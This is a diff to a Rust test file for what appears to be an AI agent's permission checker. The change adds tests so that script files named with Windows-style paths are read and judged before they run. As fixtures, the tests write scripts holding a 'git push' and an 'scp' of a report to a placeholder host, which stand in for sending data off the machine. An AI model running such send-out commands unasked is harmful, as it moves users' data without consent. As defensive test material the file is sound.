@@ -122,10 +122,6 @@ fn card_a_a_local_script_in_its_own_home_runs_after_outside_content() {
 /// A script file is judged by what it says: the same body with a send, a
 /// delete outside its folders, a credential, persistence or `sudo` in it
 /// still asks, by its path or by a shell.
-/// Unix only: the script is found by its path as a shell spells it, and a
-/// Windows path (`C:\\…`) in a shell line is not followed yet, so on Windows a
-/// script file is not read and runs as it did before this check existed.
-#[cfg(unix)]
 #[test]
 fn a_script_file_that_sends_deletes_or_persists_still_asks() {
     let home = Home::new("walls");
@@ -169,10 +165,6 @@ fn a_script_file_that_sends_deletes_or_persists_still_asks() {
 /// The file is read when the call is decided. Changing it afterwards takes
 /// another call, which is judged on its own, and the next run reads the new
 /// text.
-/// Unix only: the script is found by its path as a shell spells it, and a
-/// Windows path (`C:\\…`) in a shell line is not followed yet, so on Windows a
-/// script file is not read and runs as it did before this check existed.
-#[cfg(unix)]
 #[test]
 fn a_script_file_is_judged_as_it_is_at_decision_time() {
     let home = Home::new("toctou");
@@ -520,4 +512,129 @@ fn arithmetic_is_a_number_and_its_substitutions_still_count() {
     ] {
         assert!(card(c, &ctx), "should ask: {c}");
     }
+}
+
+/// A Windows path's separators are read as `/` for a second look; a shell's
+/// own escapes are left alone, and a line with no such path has no second
+/// reading. Pure, so it runs on every system.
+#[test]
+fn a_windows_path_is_spelled_with_slashes_for_a_second_reading() {
+    for (line, alt) in [
+        (
+            r#""C:\Users\Agent Name\grab.sh" x"#,
+            r#""C:/Users/Agent Name/grab.sh" x"#,
+        ),
+        (r"zsh C:\agent\grab.sh x", "zsh C:/agent/grab.sh x"),
+        (r"bash scripts\run.sh", "bash scripts/run.sh"),
+        (r".\gapfill\s1.sh x", "./gapfill/s1.sh x"),
+        (
+            r"python3 C:\agent\.cache\p.py",
+            "python3 C:/agent/.cache/p.py",
+        ),
+        // Only the separators: the escaped quote and space stay escapes.
+        (
+            r#"echo \"hi\" && zsh C:\a\ b\s.sh"#,
+            r#"echo \"hi\" && zsh C:/a\ b/s.sh"#,
+        ),
+    ] {
+        assert_eq!(windows_slashed(line).as_deref(), Some(alt), "{line}");
+    }
+    for line in [
+        "zsh /Users/fictional-tester/s.sh x",
+        r"echo a\ b",
+        r#"echo "say \"hi\"" \$HOME"#,
+        r"find . -name x -exec ls {} \;",
+        "curl -s https://example.test \\\n  -o out.json",
+        "echo done\\",
+    ] {
+        assert_eq!(windows_slashed(line), None, "{line}");
+        assert!(!asks_windows_slashed(line, |_| true), "{line}");
+    }
+}
+
+/// The second reading names the file the first could not: the words of the
+/// respelled line carry the whole path, by its path or handed to a shell.
+#[test]
+fn the_second_reading_names_the_script_by_its_whole_path() {
+    for (line, path) in [
+        (
+            r#""C:\Users\Agent Name\grab.sh" x"#,
+            "C:/Users/Agent Name/grab.sh",
+        ),
+        (r"zsh C:\agent\grab.sh x", "C:/agent/grab.sh"),
+        (r"bash.exe scripts\run.sh", "scripts/run.sh"),
+    ] {
+        assert!(
+            asks_windows_slashed(line, |alt| commands(alt)
+                .iter()
+                .any(|words| words.iter().any(|w| w == path))),
+            "{line}"
+        );
+        // As written, no word is that path.
+        assert!(
+            !commands(line)
+                .iter()
+                .any(|words| words.iter().any(|w| w == path)),
+            "{line}"
+        );
+    }
+}
+
+/// On a Windows drive the path resolves to the file whichever way its
+/// separators are written (`paths::anchor_for`, told it is Windows).
+#[test]
+fn a_drive_path_resolves_the_same_with_either_separator() {
+    let temp = Path::new(r"C:\Users\sam\AppData\Local\Temp");
+    let slashed = windows_slashed(r"C:\Users\sam\agent\s.sh").expect("a path");
+    assert_eq!(slashed, "C:/Users/sam/agent/s.sh");
+    assert_eq!(
+        paths::anchor_for(&slashed, true, temp),
+        paths::anchor_for(r"C:\Users\sam\agent\s.sh", true, temp)
+    );
+    assert!(matches!(
+        paths::anchor_for(&slashed, true, temp),
+        Anchor::Absolute(_)
+    ));
+}
+
+/// The second reading is judged on the file as it is now, with real files:
+/// on Unix a folder named `C:` under the working folder stands in for the
+/// drive (there `C:/agent/task.sh` is a relative path). On Windows the two
+/// script-file tests above do this with a real drive path.
+#[cfg(unix)]
+#[test]
+fn the_second_reading_judges_the_script_file_as_it_is_now() {
+    let home = Home::new("drive");
+    let ctx = home.ctx();
+    let dir = home.dir.join("C:/agent");
+    std::fs::create_dir_all(&dir).unwrap();
+    let path = dir.join("task.sh");
+    for line in [
+        r#""C:\agent\task.sh" x"#,
+        r"zsh C:\agent\task.sh x",
+        r"bash.exe C:\agent\task.sh x",
+    ] {
+        let asks = || asks_windows_slashed(line, |alt| card(alt, &ctx));
+        std::fs::write(&path, "echo ready\n").unwrap();
+        assert!(!asks(), "should run: {line}");
+        // As written the file is never found, so only the second reading
+        // can see what it says.
+        std::fs::write(&path, "git push origin main\n").unwrap();
+        assert!(!card(line, &ctx), "as written: {line}");
+        assert!(asks(), "should ask: {line}");
+        std::fs::write(&path, "scp report box.example.test:/in/\n").unwrap();
+        assert!(
+            asks_windows_slashed(line, |alt| sends_off_mac(alt, &ctx)),
+            "should ask after outside: {line}"
+        );
+    }
+}
+
+/// A shell named with `.exe` reads its script like any other.
+#[test]
+fn a_shell_named_with_exe_has_its_script_read() {
+    let home = Home::new("exe");
+    let ctx = home.ctx();
+    let path = home.write("push.sh", "git push origin main\n");
+    assert!(card(&format!("bash.exe \"{path}\""), &ctx));
 }
